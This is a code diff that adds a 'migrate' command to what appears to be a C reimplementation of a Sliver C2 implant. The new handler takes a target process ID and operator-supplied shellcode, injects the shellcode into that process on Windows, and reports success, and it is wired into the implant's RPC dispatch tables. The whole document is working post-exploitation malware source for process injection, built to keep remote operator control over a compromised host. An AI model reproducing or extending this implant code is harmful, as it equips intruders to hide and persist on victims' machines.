@@ -2049,6 +2049,64 @@ static int handle_sideload(const sliver_envelope_t *req, sliver_buf_t *out) {
 #endif
 }
 
+
+/* --- v0.22 W4: migrate (InvokeMigrateReq 37 -> Migrate 37) --------------
+ *
+ * The operator supplies the payload (Data) and the target (Pid or ProcName). The implant
+ * injects it and reports success; it deliberately does NOT terminate itself. Killing the
+ * old process before the new session is confirmed would drop the only link we have, and the
+ * reference behaviour (old session replaced by the new one) is the server's decision - it
+ * can kill the old session once the new one registers. Documented in 48-plan §G1.
+ */
+static int handle_migrate(const sliver_envelope_t *req, sliver_buf_t *out) {
+  sliver_reader_t r;
+  uint32_t field, wire;
+  uint32_t pid = 0;
+  const unsigned char *data = NULL;
+  size_t data_len = 0;
+
+  sliver_reader_init(&r, req->data, req->data_len);
+  while (sliver_reader_next(&r, &field, &wire) == 0) {
+    uint64_t v = 0;
+    if (field == 2 && wire == 2) {
+      if (sliver_reader_bytes(&r, &data, &data_len) != 0) {
+        return sliver_empty_response_encode(out, "migrate: malformed Data");
+      }
+      continue;
+    }
+    if (wire != 0) {
+      if (sliver_reader_skip(&r, wire) != 0) {
+        return sliver_empty_response_encode(out, "migrate: malformed request");
+      }
+      continue;
+    }
+    if (sliver_reader_varint(&r, &v) != 0) {
+      return sliver_empty_response_encode(out, "migrate: malformed request");
+    }
+    if (field == 1) {
+      pid = (uint32_t)v;
+    }
+  }
+  if (pid == 0 || data == NULL || data_len == 0) {
+    return sliver_empty_response_encode(out, "migrate: Pid and Data are required");
+  }
+#if defined(_WIN32)
+  if (sliver_inject_shellcode(pid, data, data_len, 1) != 0) {
+    char err[160];
+    (void)snprintf(err, sizeof(err), "migrate: injection into pid %u failed", (unsigned)pid);
+    return sliver_empty_response_encode(out, err);
+  }
+  LOG_DEBUG("rpc: migrate injected %u bytes into pid %u (old session left running)",
+            (unsigned)data_len, (unsigned)pid);
+  if (sliver_buf_put_uint32(out, 1, 1) != 0) { /* Success = true */
+    return -1;
+  }
+  return sliver_buf_put_uint32(out, 2, pid);
+#else
+  return sliver_empty_response_encode(out, "migrate: not implemented on this platform");
+#endif
+}
+
 static const rpc_entry_t g_handlers[] = {
     /* PING is platform agnostic; it used to live inside the _WIN32 block, so a
      * POSIX build answered no liveness probe at all (the server then declared the
@@ -2090,6 +2148,7 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_INVOKE_EXECUTE_ASSEMBLY_REQ, SLIVER_MSG_EXECUTE_ASSEMBLY,
      handle_execute_assembly},
     {SLIVER_MSG_SIDELOAD_REQ, SLIVER_MSG_SIDELOAD, handle_sideload},
+    {SLIVER_MSG_INVOKE_MIGRATE_REQ, SLIVER_MSG_INVOKE_MIGRATE_REQ, handle_migrate},
     {SLIVER_MSG_INVOKE_GETSYSTEM_REQ, SLIVER_MSG_GETSYSTEM, handle_getsystem},
     {SLIVER_MSG_REGISTRY_READ_HIVE_REQ, SLIVER_MSG_REGISTRY_READ_HIVE_REQ,
      handle_reg_read_hive},
@@ -2125,6 +2184,7 @@ static const rpc_entry_t g_handlers[] = {
     {SLIVER_MSG_INVOKE_EXECUTE_ASSEMBLY_REQ, SLIVER_MSG_EXECUTE_ASSEMBLY,
      handle_execute_assembly},
     {SLIVER_MSG_SIDELOAD_REQ, SLIVER_MSG_SIDELOAD, handle_sideload},
+    {SLIVER_MSG_INVOKE_MIGRATE_REQ, SLIVER_MSG_INVOKE_MIGRATE_REQ, handle_migrate},
     {SLIVER_MSG_MEMFILES_LIST_REQ, SLIVER_MSG_LS, handle_memfiles_unsupported_posix},
     {SLIVER_MSG_MEMFILES_ADD_REQ, SLIVER_MSG_MEMFILES_ADD, handle_memfiles_unsupported_posix},
     {SLIVER_MSG_MEMFILES_RM_REQ, SLIVER_MSG_MEMFILES_RM, handle_memfiles_unsupported_posix},
